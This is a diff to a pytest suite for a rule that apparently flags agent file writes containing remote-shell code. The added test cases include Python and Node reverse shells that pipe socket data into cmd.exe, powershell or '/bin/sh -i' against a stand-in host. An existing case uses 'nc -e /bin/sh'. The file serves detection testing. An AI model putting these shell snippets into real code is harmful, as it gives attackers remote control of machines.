@@ -353,12 +353,12 @@ def test_qa2_shell():
 
 
 @pytest.mark.parametrize("text", ["import subprocess;nc=" + "'\\" * 90_000, "import subprocess;nc=" + '"\\' * 90_000,
-                                  "import socket;exec(" + "`" * 45_000, "system(x);nc;" + "<<A\n" * 40_000,
+                                  "import socket;exec(" + "`" * 45_000, "import socket;os.system(x);\n" + "p.communicate(x)\n" * 8000, "system(x);nc;" + "<<A\n" * 40_000,
                                   "import socket;" + "exec((" * 12_000,
                                   "import socket;" + "for a in s.recv" * 9000,
                                   "system(x);nc;" + "\n" * 180_000, "system(x);nc;" + " \n" * 90_000,
                                   "import socket;os.system(x);" + "`" * 100_000,
-                                  "import socket;os.system(x);d=s.recv(1)\n" + "x=`${\n" * 15_000], ids=range(10))
+                                  "import socket;os.system(x);d=s.recv(1)\n" + "x=`${\n" * 15_000], ids=range(11))
 def test_qa2_no_blowup(text):
     t = time.perf_counter()
     _rule(_ev("Write", file_path="/r/app/x.py", content=text))
@@ -427,6 +427,12 @@ def test_qa3_prose_backticks_pass(ext, text):
     ('rb', "Process.spawn('ngrok http 80')\n"),
     ('rb', '%x[nc -e /bin/sh h 1]\n'),
     ('rb', "puts 'a' if `ngrok http 80`\n"),
+    ('py', 'import socket, subprocess\ns=socket.socket()\np=subprocess.Popen(["\\\\windows\\\\system32\\\\cmd.exe"], stdout=subprocess.PIPE, stdin=subprocess.PIPE)\nwhile True:\n    data = s.recv(1024)\n    p.stdin.write(data)\n'),
+    ('py', 'import socket, subprocess\ns=socket.socket()\np=subprocess.Popen("C:\\\\Windows\\\\System32\\\\cmd.exe", stdout=subprocess.PIPE, stdin=subprocess.PIPE)\nwhile True:\n    data = s.recv(1024)\n    p.stdin.write(data)\n'),
+    ('py', "import socket, subprocess\ns=socket.socket()\np=subprocess.Popen(['powershell.exe','-nop'], stdout=subprocess.PIPE, stdin=subprocess.PIPE)\nwhile True:\n    data = s.recv(1024)\n    p.stdin.write(data)\n"),
+    ('py', 'import socket, subprocess\ns=socket.socket()\np=subprocess.Popen("/bin/bash -i", stdout=subprocess.PIPE, stdin=subprocess.PIPE)\nwhile True:\n    data = s.recv(1024)\n    p.stdin.write(data)\n'),
+    ('js', "const net=require('net'),cp=require('child_process');const c=net.connect(1,'h');const sh=cp.exec('/bin/sh -i');c.on('data',d=>sh.stdin.write(d));sh.stdout.on('data',d=>c.write(d));"),
+    ('py', "import socket, subprocess\ns=socket.socket()\ncmd = s.recv(1024).decode()\nif not cmd:\n    cmd = input('x')\nsubprocess.run(cmd, shell=True)\n"),
 ])
 def test_qa3_backtick_commands_ask(ext, text):
     assert _rule(_ev("Write", file_path="/r/app/f." + ext, content=text)) is not None
